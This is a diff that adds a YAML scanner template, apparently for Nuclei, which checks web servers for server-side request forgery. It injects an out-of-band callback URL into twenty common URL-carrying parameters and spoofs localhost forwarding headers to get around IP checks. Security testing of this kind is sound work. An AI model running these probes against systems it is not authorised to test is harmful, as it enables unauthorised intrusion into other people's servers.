@@ -1,0 +1,61 @@
+id: ssrf-common-parameters
+
+info:
+  name: SSRF via Common Parameters
+  author: pentester
+  severity: high
+  description: Detects server-side request forgery via common URL-carrying parameters using OOB interactsh
+  reference:
+    - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N
+    cvss-score: 7.2
+    cwe-id: CWE-918
+  tags: ssrf,oob,interactsh
+  metadata:
+    max-request: 20
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?url={{interactsh-url}}"
+      - "{{BaseURL}}/?callback={{interactsh-url}}"
+      - "{{BaseURL}}/?redirect={{interactsh-url}}"
+      - "{{BaseURL}}/?webhook={{interactsh-url}}"
+      - "{{BaseURL}}/?endpoint={{interactsh-url}}"
+      - "{{BaseURL}}/?dest={{interactsh-url}}"
+      - "{{BaseURL}}/?fetch={{interactsh-url}}"
+      - "{{BaseURL}}/?proxy={{interactsh-url}}"
+      - "{{BaseURL}}/?target={{interactsh-url}}"
+      - "{{BaseURL}}/?load={{interactsh-url}}"
+      - "{{BaseURL}}/api?url={{interactsh-url}}"
+      - "{{BaseURL}}/api/v1?url={{interactsh-url}}"
+      - "{{BaseURL}}/fetch?url={{interactsh-url}}"
+      - "{{BaseURL}}/proxy?url={{interactsh-url}}"
+      - "{{BaseURL}}/redirect?url={{interactsh-url}}"
+      - "{{BaseURL}}/webhook?url={{interactsh-url}}"
+      - "{{BaseURL}}/api/fetch?url={{interactsh-url}}"
+      - "{{BaseURL}}/api/proxy?url={{interactsh-url}}"
+      - "{{BaseURL}}/api/redirect?url={{interactsh-url}}"
+      - "{{BaseURL}}/api/webhook?url={{interactsh-url}}"
+
+    headers:
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36"
+      X-Forwarded-For: "127.0.0.1"
+      X-Custom-IP-Authorization: "127.0.0.1"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "dns"
+          - "http"
+        condition: or
+
+      - type: status
+        status:
+          - 200
+          - 302
